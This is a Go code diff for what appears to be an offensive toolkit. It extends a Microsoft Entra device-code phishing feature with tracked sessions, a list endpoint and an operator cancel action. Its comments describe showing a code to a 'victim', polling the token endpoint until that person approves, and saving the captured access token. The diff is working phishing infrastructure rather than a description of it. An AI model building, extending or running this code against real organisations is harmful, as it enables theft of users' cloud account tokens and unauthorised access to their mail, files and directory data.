@@ -76,6 +76,8 @@ func Start(addr, port string, openBrowser bool) {
 
 	mux.HandleFunc("/api/devicecode/start", handleDeviceCodeStart)
 	mux.HandleFunc("/api/devicecode/stream/", handleDeviceCodeStream)
+	mux.HandleFunc("/api/devicecode/list", handleDeviceCodeList)
+	mux.HandleFunc("/api/devicecode/", handleDeviceCodeByID)
 
 	mux.HandleFunc("/api/entra/users", handleEntraUsers)
 	mux.HandleFunc("/api/entra/serviceprincipals", handleEntraServicePrincipals)
@@ -680,8 +682,26 @@ func handleGraphOneDrive(w http.ResponseWriter, r *http.Request) {
 
 // ── Device Code Flow ─────────────────────────────────────────────────────────
 
+// dcSession tracks one in-flight device-code phishing session — what was
+// shown to the victim, how the polling loop is doing, and the eventual
+// outcome (token saved, expired, declined, cancelled). The SessionsTable
+// in the Tokens page polls /api/devicecode/list to render this state.
 type dcSession struct {
+	SessionID        string    `json:"sessionId"`
+	Label            string    `json:"label"`
+	UserCode         string    `json:"userCode"`
+	VerificationURI  string    `json:"verificationUri"`
+	ClientID         string    `json:"clientId"`
+	TenantID         string    `json:"tenantId"`
+	Scope            string    `json:"scope"`
+	StartedAt        time.Time `json:"startedAt"`
+	Deadline         time.Time `json:"deadline"`
+	Status           string    `json:"status"` // pending | approved | expired | failed | cancelled
+	ErrorMessage     string    `json:"errorMessage,omitempty"`
+	ResultingTokenID string    `json:"resultingTokenId,omitempty"`
+
 	resultCh chan dcResult
+	cancelCh chan struct{}
 }
 
 type dcResult struct {
@@ -693,6 +713,43 @@ var (
 	dcMu       sync.Mutex
 	dcSessions = make(map[string]*dcSession)
 )
+
+func (s *dcSession) setStatus(status, errMsg, tokenID string) {
+	dcMu.Lock()
+	defer dcMu.Unlock()
+	s.Status = status
+	if errMsg != "" {
+		s.ErrorMessage = errMsg
+	}
+	if tokenID != "" {
+		s.ResultingTokenID = tokenID
+	}
+}
+
+// listDeviceCodeSessions returns a snapshot of every tracked session,
+// ordered newest-first. Marks pending sessions whose deadline has passed
+// as expired so the UI can drop them from the polling carousel.
+func listDeviceCodeSessions() []dcSession {
+	dcMu.Lock()
+	defer dcMu.Unlock()
+	out := make([]dcSession, 0, len(dcSessions))
+	now := time.Now()
+	for _, s := range dcSessions {
+		if s.Status == "pending" && now.After(s.Deadline) {
+			s.Status = "expired"
+		}
+		out = append(out, *s)
+	}
+	// Sort newest-first by StartedAt.
+	for i := 0; i < len(out); i++ {
+		for j := i + 1; j < len(out); j++ {
+			if out[j].StartedAt.After(out[i].StartedAt) {
+				out[i], out[j] = out[j], out[i]
+			}
+		}
+	}
+	return out
+}
 
 type deviceCodeResponse struct {
 	DeviceCode      string `json:"device_code"`
@@ -748,11 +805,6 @@ func handleDeviceCodeStart(w http.ResponseWriter, r *http.Request) {
 	}
 
 	sessionID := newRunID()
-	sess := &dcSession{resultCh: make(chan dcResult, 1)}
-	dcMu.Lock()
-	dcSessions[sessionID] = sess
-	dcMu.Unlock()
-
 	interval := dc.Interval
 	if interval < 5 {
 		interval = 5
@@ -761,21 +813,47 @@ func handleDeviceCodeStart(w http.ResponseWriter, r *http.Request) {
 	if expiresIn == 0 {
 		expiresIn = 900
 	}
+	now := time.Now()
+	sess := &dcSession{
+		SessionID:       sessionID,
+		Label:           "devicecode-" + sessionID[:6],
+		UserCode:        dc.UserCode,
+		VerificationURI: dc.VerificationURI,
+		ClientID:        req.ClientID,
+		TenantID:        req.TenantID,
+		Scope:           req.Scope,
+		StartedAt:       now,
+		Deadline:        now.Add(time.Duration(expiresIn) * time.Second),
+		Status:          "pending",
+		resultCh:        make(chan dcResult, 1),
+		cancelCh:        make(chan struct{}),
+	}
+	dcMu.Lock()
+	dcSessions[sessionID] = sess
+	dcMu.Unlock()
 
 	go func() {
 		defer func() {
-			time.AfterFunc(20*time.Minute, func() {
+			// Keep finished sessions around so the SessionsTable can show
+			// their final state for a while; clean after 1 hour.
+			time.AfterFunc(time.Hour, func() {
 				dcMu.Lock()
 				delete(dcSessions, sessionID)
 				dcMu.Unlock()
 			})
 		}()
 
-		deadline := time.Now().Add(time.Duration(expiresIn) * time.Second)
+		deadline := sess.Deadline
 		tokenEndpoint := "https://login.microsoftonline.com/" + req.TenantID + "/oauth2/v2.0/token"
 
 		for time.Now().Before(deadline) {
-			time.Sleep(time.Duration(interval) * time.Second)
+			select {
+			case <-sess.cancelCh:
+				sess.setStatus("cancelled", "cancelled by operator", "")
+				sess.resultCh <- dcResult{err: "cancelled"}
+				return
+			case <-time.After(time.Duration(interval) * time.Second):
+			}
 
 			pollForm := url.Values{
 				"grant_type":  {"urn:ietf:params:oauth:grant-type:device_code"},
@@ -813,23 +891,28 @@ func handleDeviceCodeStart(w http.ResponseWriter, r *http.Request) {
 					Scopes:       req.Scope,
 				}
 				if saveErr := store.Save(entry); saveErr != nil {
+					sess.setStatus("failed", "token acquired but save failed: "+saveErr.Error(), "")
 					sess.resultCh <- dcResult{err: "token acquired but save failed: " + saveErr.Error()}
 					return
 				}
+				sess.setStatus("approved", "", entry.ID)
 				sess.resultCh <- dcResult{entry: &entry}
 				return
 			case "authorization_pending", "authorization_declined":
 				if tr.Error == "authorization_declined" {
+					sess.setStatus("failed", "authorization declined by user", "")
 					sess.resultCh <- dcResult{err: "authorization declined by user"}
 					return
 				}
 			case "slow_down":
 				interval += 5
 			default:
+				sess.setStatus("failed", tr.Error+": "+tr.ErrorDesc, "")
 				sess.resultCh <- dcResult{err: tr.Error + ": " + tr.ErrorDesc}
 				return
 			}
 		}
+		sess.setStatus("expired", "device code expired — user did not authenticate in time", "")
 		sess.resultCh <- dcResult{err: "device code expired — user did not authenticate in time"}
 	}()
 
@@ -840,6 +923,57 @@ func handleDeviceCodeStart(w http.ResponseWriter, r *http.Request) {
 		"message":         dc.Message,
 		"expiresIn":       expiresIn,
 	})
+}
+
+// handleDeviceCodeList: GET /api/devicecode/list. The session table polls
+// this every 5s to refresh.
+func handleDeviceCodeList(w http.ResponseWriter, r *http.Request) {
+	if r.Method != http.MethodGet {
+		jsonError(w, "method not allowed", http.StatusMethodNotAllowed)
+		return
+	}
+	respondJSON(w, listDeviceCodeSessions())
+}
+
+// handleDeviceCodeByID: POST /api/devicecode/{id}/cancel. Signals the
+// polling goroutine to abort.
+func handleDeviceCodeByID(w http.ResponseWriter, r *http.Request) {
+	path := strings.TrimPrefix(r.URL.Path, "/api/devicecode/")
+	parts := strings.SplitN(path, "/", 2)
+	id := parts[0]
+	action := ""
+	if len(parts) == 2 {
+		action = parts[1]
+	}
+	if id == "" {
+		jsonError(w, "missing session id", http.StatusBadRequest)
+		return
+	}
+	if action != "cancel" {
+		jsonError(w, "unknown action", http.StatusNotFound)
+		return
+	}
+	if r.Method != http.MethodPost {
+		jsonError(w, "method not allowed", http.StatusMethodNotAllowed)
+		return
+	}
+	dcMu.Lock()
+	sess, ok := dcSessions[id]
+	dcMu.Unlock()
+	if !ok {
+		jsonError(w, "session not found", http.StatusNotFound)
+		return
+	}
+	if sess.Status != "pending" {
+		jsonError(w, "session already in terminal state: "+sess.Status, http.StatusConflict)
+		return
+	}
+	// Best-effort signal — channel may already be drained / re-used.
+	select {
+	case sess.cancelCh <- struct{}{}:
+	default:
+	}
+	respondJSON(w, map[string]string{"status": "cancel signalled"})
 }
 
 func handleDeviceCodeStream(w http.ResponseWriter, r *http.Request) {
